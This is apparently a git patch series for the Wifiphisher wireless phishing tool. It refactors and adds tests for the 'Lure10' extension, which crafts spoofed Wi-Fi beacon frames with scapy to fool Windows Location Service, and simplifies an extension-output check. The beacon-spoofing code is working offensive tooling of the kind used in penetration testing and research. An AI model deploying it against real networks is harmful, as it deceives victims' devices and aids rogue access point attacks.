@@ -1,0 +1,476 @@
+From f68c94a75c4a60f6aa4f2cddb1eb3b0451a26a23 Mon Sep 17 00:00:00 2001
+From: Brian Smith <brian.smith@riseup.net>
+Date: Fri, 14 Jul 2017 13:26:51 -0400
+Subject: [PATCH 1/3] refactor(lure10): increase performance by using new
+ algorithms
+
+Increase the performance by refactoring the code and changing the
+algorithms in the lure10 module.
+---
+ wifiphisher/common/constants.py  |   2 +
+ wifiphisher/extensions/lure10.py | 117 +++++++++++++++++--------------
+ 2 files changed, 67 insertions(+), 52 deletions(-)
+
+diff --git a/wifiphisher/common/constants.py b/wifiphisher/common/constants.py
+index c3a2ef05..aaa24ae6 100644
+--- a/wifiphisher/common/constants.py
++++ b/wifiphisher/common/constants.py
+@@ -68,6 +68,8 @@
+ # i) AP, ii) Extensions, iii) Internet
+ OP_MODE6 = 0x6
+ 
++AP_RATES = "\x0c\x12\x18\x24\x30\x48\x60\x6c"
++
+ # Console colors
+ W = '\033[0m'    # white (normal)
+ R = '\033[31m'   # red
+diff --git a/wifiphisher/extensions/lure10.py b/wifiphisher/extensions/lure10.py
+index 2fa35b30..1999479d 100644
+--- a/wifiphisher/extensions/lure10.py
++++ b/wifiphisher/extensions/lure10.py
+@@ -6,101 +6,114 @@
+ Location Service
+ """
+ 
+-import struct
+ import wifiphisher.common.constants as constants
+ import scapy.layers.dot11 as dot11
+ 
+ 
+ class Lure10(object):
+     """
+-    Sends a number of beacons to fool Windows Location Service.
++    Sends a number of beacons to fool Windows Location Service
+     """
+ 
+     def __init__(self, shared_data):
+         """
+-        Setup the class with all the given arguments.
++        Setup the class with all the given arguments
+ 
+-        :param self: A Lure10 object.
++        :param self: A Lure10 object
+         :param data: Shared data from main engine
+         :type self: Deauthentication
+-        :type data: dictionary
++        :type data: dict
+         :return: None
+         :rtype: None
+         """
+ 
+-        self.first = True
+-        self.first_output = True
++        self.first_run = True
++        self.should_notify = False
+         self.data = shared_data
+-        self.beacons_num = 0
+ 
+     def get_packet(self, pkt):
+         """
+-        We start broadcasting the beacons on the first received packet.
++        We start broadcasting the beacons on the first received packet
+ 
+-        :param self: A Lure10 object.
+-        :param packet: A scapy.layers.RadioTap object.
++        :param self: A Lure10 object
++        :param packet: A scapy.layers.RadioTap object
+         :type self: Lure10
+         :type packet: scapy.layers.RadioTap
+-        :return: list with the crafted beacon frames
+-        :rtype: list
++        :return: A tuple containing ["*"] followed by a list of
++            the crafted beacon frames
++        :rtype: tuple(list, list)
++        .. warning: pkt is not used here but should not be removed since
++            this prototype is requirement
+         """
+ 
+-        beacons = []
+-
+-        if self.first:
+-            if self.data.args.lure10_exploit:
+-                area_file = constants.LOCS_DIR + self.data.args.lure10_exploit
+-                with open(area_file) as a_file:
+-                    wlans = [x.strip() for x in a_file.readlines()]
+-                    for wlan in wlans:
+-                        bssid, essid = wlan.split(' ', 1)
+-                        # Frequency for channel 7
+-                        frequency = struct.pack("<h", 2407 + 7 * 5)
+-                        ap_rates = "\x0c\x12\x18\x24\x30\x48\x60\x6c"
+-                        frame = dot11.RadioTap(len=18,
+-                                               present='Flags+Rate+Channel+dBm_AntSignal+Antenna',
+-                                               notdecoded='\x00\x6c' + \
+-                                               frequency + '\xc0\x00\xc0\x01\x00\x00') \
+-                                               / dot11.Dot11(subtype=8, \
+-                                               addr1='ff:ff:ff:ff:ff:ff', \
+-                                               addr2=bssid, \
+-                                               addr3=bssid) / dot11.Dot11Beacon(cap=0x2105) \
+-                                               / dot11.Dot11Elt(ID='SSID', \
+-                                               info="") / dot11.Dot11Elt(ID='Rates', \
+-                                               info=ap_rates) / dot11.Dot11Elt(ID='DSset', \
+-                                               info=chr(7))
+-                        beacons.append(frame)
+-            self.beacons_num = len(beacons)
+-            self.first = False
+-
+-        return (["*"], beacons)
++        # only run this code once
++        if self.first_run and self.data.args.lure10_exploit:
++
++            # setup our data structures inside the if for a better performance
++            beacons = list()
++            bssid = str()
++
++            # locate the lure10 file
++            area_file = constants.LOCS_DIR + self.data.args.lure10_exploit
++
++            # open the file
++            with open(area_file) as _file:
++                for line in _file:
++                    # remove any white space and store the bssid(fist word)
++                    line.strip()
++                    bssid = line.split(" ", 1)[0]
++
++                    # craft the required packet parts
++                    frame_part_0 = dot11.RadioTap()
++                    frame_part_1 = dot11.Dot11(subtype=8, addr1=constants.WIFI_BROADCAST,
++                                               addr2=bssid, addr3=bssid)
++                    frame_part_2 = dot11.Dot11Beacon(cap=0x2105)
++                    frame_part_3 = dot11.Dot11Elt(ID="SSID", info="")
++                    frame_part_4 = dot11.Dot11Elt(ID="Rates", info=constants.AP_RATES)
++                    frame_part_5 = dot11.Dot11Elt(ID="DSset", info=chr(7))
++
++                    # create a complete packet by combining the parts
++                    complete_frame = (frame_part_0 / frame_part_1 / frame_part_2 / frame_part_3 /
++                                      frame_part_4 / frame_part_5)
++
++                    # add the frame to the list
++                    beacons.append(complete_frame)
++
++                    # make sure this block is never executed again and the notification occurs
++                    self.first_run = False
++                    self.should_notify = True
++
++            return (["*"], beacons)
+ 
+     def send_output(self):
+         """
+-        Sending a Lure10 note only on the first time.
++        Sending Lure10 notification
+ 
+-        :param self: A Lure10 object.
++        :param self: A Lure10 object
+         :type self: Lure10
+-        :return: list
++        :return: list of notification messages
+         :rtype: list
++        .. note: Only sends notification for the first time to reduce
++            clutters
+         """
+ 
+-        if self.data.args.lure10_exploit and self.first_output:
++        # only run it once the packet crafting is done
++        if self.should_notify and self.data.args.lure10_exploit:
+ 
+-            self.first_output = False
++            # make sure this block is not executed again
++            self.should_notify = False
+ 
+-            return ["Lure10 - Sending " +
+-                    str(self.beacons_num) +
+-                    " beacons to spoof location service"]
++            return ["Lure10 - Spoofing location services"]
+ 
+     def send_channels(self):
+         """
+         Send all interested channels
+ 
+-        :param self: A Lure10 object.
++        :param self: A Lure10 object
+         :type self: Lure10
+-        :return: A list with all the channels interested.
++        :return: A list with all the channels interested
+         :rtype: list
++        .. note: Only the channel of the target AP is sent here
+         """
+ 
+         return [self.data.target_ap_channel]
+
+From 28386d59ebf1993d227aba1915c0292ca139c00f Mon Sep 17 00:00:00 2001
+From: Brian Smith <brian.smith@riseup.net>
+Date: Sat, 19 Aug 2017 15:35:10 -0400
+Subject: [PATCH 2/3] chore(lure10): add test cases
+
+Add test cases for all the methods for lure10 extension. The coverage is
+at %100. Also some logical errors were fixed upon testing.
+---
+ tests/test_lure10.py             | 164 +++++++++++++++++++++++++++++++
+ wifiphisher/extensions/lure10.py |  22 ++---
+ 2 files changed, 170 insertions(+), 16 deletions(-)
+ create mode 100644 tests/test_lure10.py
+
+diff --git a/tests/test_lure10.py b/tests/test_lure10.py
+new file mode 100644
+index 00000000..193e6c39
+--- /dev/null
++++ b/tests/test_lure10.py
+@@ -0,0 +1,164 @@
++""" This module tests the interface module """
++
++import io
++import collections
++import unittest
++import mock
++import wifiphisher.extensions.lure10 as lure10
++import wifiphisher.common.constants as constants
++
++
++class TestLure10(unittest.TestCase):
++    """ Tests Lure10 class """
++
++    def setUp(self):
++        """ Set up the variables """
++
++        self.pkt = None
++        self.channel = 6
++
++        custom_tuple = collections.namedtuple("test", "args target_ap_channel")
++        custom_tuple1 = collections.namedtuple("test1", "lure10_exploit")
++        data0 = custom_tuple1("test")
++        data1 = custom_tuple(data0, self.channel)
++        data2 = custom_tuple1(None)
++        data3 = custom_tuple(data2, self.channel)
++
++        self._object0 = lure10.Lure10(data1)
++        self._object1 = lure10.Lure10(data3)
++
++    def test_get_packet_first_run_no_argument_empty(self):
++        """
++        Test get_packet method on the first run when the lure10_exploit argument
++        is not given and the expected result is (["*"], [])
++        """
++
++        actual = self._object1.get_packet(self.pkt)
++
++        expected = (["*"], [])
++
++        self.assertEqual(actual, expected)
++
++    def test_get_packet_secon_run_no_argument_emtpy(self):
++        """
++        Test get_packet method on the second run when the lure10_exploit argument
++        is not given and the expected result is (["*"], [])
++        """
++
++        self._object1.get_packet(self.pkt)
++        actual = self._object1.get_packet(self.pkt)
++
++        expected = (["*"], [])
++
++        self.assertEqual(actual, expected)
++
++    def test_get_packet_first_run_argument_packet(self):
++        """
++        Test get_packet method on the first run when the lure10_exploit argument
++        is given and the expected result is the packets
++        """
++
++        bssid0 = "11:11:11:11:11:11"
++        bssid1 = "22:22:22:22:22:22"
++
++        content = io.StringIO(u"{} one\n{} two".format(bssid0, bssid1))
++        with mock.patch("wifiphisher.extensions.lure10.open", return_value=content, create=True):
++            result = list(self._object0.get_packet(self.pkt))
++
++        self.assertEqual(result[1][0].subtype, 8)
++        self.assertEqual(result[1][0].addr1, constants.WIFI_BROADCAST)
++        self.assertEqual(result[1][0].addr2, bssid0)
++        self.assertEqual(result[1][0].addr3, bssid0)
++
++        self.assertEqual(result[1][1].subtype, 8)
++        self.assertEqual(result[1][1].addr1, constants.WIFI_BROADCAST)
++        self.assertEqual(result[1][1].addr2, bssid1)
++        self.assertEqual(result[1][1].addr3, bssid1)
++
++    def test_get_packet_second_run_argument_empty(self):
++        """
++        Test get_packet method on the second run when the lure10_exploit argument
++        is given and the expected result is no packets
++        """
++
++        bssid0 = "11:11:11:11:11:11"
++        bssid1 = "22:22:22:22:22:22"
++
++        content = io.StringIO(u"{} one\n{} two".format(bssid0, bssid1))
++        with mock.patch("wifiphisher.extensions.lure10.open", return_value=content, create=True):
++            self._object0.get_packet(self.pkt)
++
++        actual = self._object0.get_packet(self.pkt)
++
++        expected = (["*"], [])
++
++        self.assertEqual(actual, expected)
++
++    def test_send_output_before_first_run_with_argument_empty(self):
++        """
++        Test send_output method before the first run of get_packet and the
++        lure10_exploit argument is given. The expected output is an empty
++        list
++        """
++
++        result = self._object0.send_output()
++
++        self.assertEqual([], result)
++
++    def test_send_output_after_first_run_with_argument_proper(self):
++        """
++        Test send_output method after the first run of get_packet and the
++        lure10_exploit argument is given. The expected output is the proper
++        message
++        """
++
++        bssid0 = "11:11:11:11:11:11"
++        bssid1 = "22:22:22:22:22:22"
++
++        content = io.StringIO(u"{} one\n{} two".format(bssid0, bssid1))
++        with mock.patch("wifiphisher.extensions.lure10.open", return_value=content, create=True):
++            self._object0.get_packet(self.pkt)
++
++        result = self._object0.send_output()
++        expected = ["Lure10 - Spoofing location services"]
++        self.assertEqual(result, expected)
++
++    def test_send_output_before_first_run_no_argument_empty(self):
++        """
++        Test send_output method before the first run of get_packet and the
++        lure10_exploit argument is not given. The expected output is an empty
++        list
++        """
++
++        result = self._object1.send_output()
++
++        self.assertEqual([], result)
++
++    def test_send_output_after_first_run_no_argument_empty(self):
++        """
++        Test send_output method after the first run of get_packet and the
++        lure10_exploit argument is not given. The expected output is an empty
++        list
++        """
++
++        bssid0 = "11:11:11:11:11:11"
++        bssid1 = "22:22:22:22:22:22"
++
++        content = io.StringIO(u"{} one\n{} two".format(bssid0, bssid1))
++        with mock.patch("wifiphisher.extensions.lure10.open", return_value=content, create=True):
++            self._object1.get_packet(self.pkt)
++
++        self._object1.send_output()
++        result = self._object1.send_output()
++
++        self.assertEqual([], result)
++
++    def test_send_channels_proper(self):
++        """
++        Test send_channels method to make sure that the expected result of the
++        target channel is returned
++        """
++
++        result = self._object0.send_channels()
++
++        self.assertEqual(result, [self.channel])
+diff --git a/wifiphisher/extensions/lure10.py b/wifiphisher/extensions/lure10.py
+index 1999479d..ac1e7147 100644
+--- a/wifiphisher/extensions/lure10.py
++++ b/wifiphisher/extensions/lure10.py
+@@ -28,7 +28,6 @@ def __init__(self, shared_data):
+         """
+ 
+         self.first_run = True
+-        self.should_notify = False
+         self.data = shared_data
+ 
+     def get_packet(self, pkt):
+@@ -46,17 +45,14 @@ def get_packet(self, pkt):
+             this prototype is requirement
+         """
+ 
++        beacons = list()
++        bssid = str()
++
+         # only run this code once
+         if self.first_run and self.data.args.lure10_exploit:
+-
+-            # setup our data structures inside the if for a better performance
+-            beacons = list()
+-            bssid = str()
+-
+             # locate the lure10 file
+             area_file = constants.LOCS_DIR + self.data.args.lure10_exploit
+ 
+-            # open the file
+             with open(area_file) as _file:
+                 for line in _file:
+                     # remove any white space and store the bssid(fist word)
+@@ -81,9 +77,8 @@ def get_packet(self, pkt):
+ 
+                     # make sure this block is never executed again and the notification occurs
+                     self.first_run = False
+-                    self.should_notify = True
+ 
+-            return (["*"], beacons)
++        return (["*"], beacons)
+ 
+     def send_output(self):
+         """
+@@ -97,13 +92,8 @@ def send_output(self):
+             clutters
+         """
+ 
+-        # only run it once the packet crafting is done
+-        if self.should_notify and self.data.args.lure10_exploit:
+-
+-            # make sure this block is not executed again
+-            self.should_notify = False
+-
+-            return ["Lure10 - Spoofing location services"]
++        return (not self.first_run and self.data.args.lure10_exploit and
++                ["Lure10 - Spoofing location services"] or [])
+ 
+     def send_channels(self):
+         """
+
+From 6be4a350025b5a2f2d1ad0eb7d91059034f312e3 Mon Sep 17 00:00:00 2001
+From: Anakin <anakin1028@gmail.com>
+Date: Sun, 20 Aug 2017 13:34:38 +0800
+Subject: [PATCH 3/3] Revert "fix(em): catch None TypeError in em.get_output"
+
+Instead of doing try..catch, we solve the root casue directly
+
+This reverts commit 64498f1f37c14230e17c32ef36ed7f122e27dd81.
+---
+ wifiphisher/common/extensions.py | 11 +++--------
+ 1 file changed, 3 insertions(+), 8 deletions(-)
+
+diff --git a/wifiphisher/common/extensions.py b/wifiphisher/common/extensions.py
+index 0fa4bf9f..ad90ec2d 100644
+--- a/wifiphisher/common/extensions.py
++++ b/wifiphisher/common/extensions.py
+@@ -292,14 +292,9 @@ def get_output(self):
+         output = []
+         for extension in self._extensions:
+             m_output = extension.send_output()
+-            # catch the exception if m_output is None
+-            try:
+-                num_of_lines = len(m_output)
+-                if num_of_lines > 0:
+-                    output += m_output
+-            except TypeError:
+-                pass
+-
++            num_of_lines = len(m_output)
++            if m_output and num_of_lines > 0:
++                output += m_output
+         return output
+ 
+     def _process_packet(self, pkt):
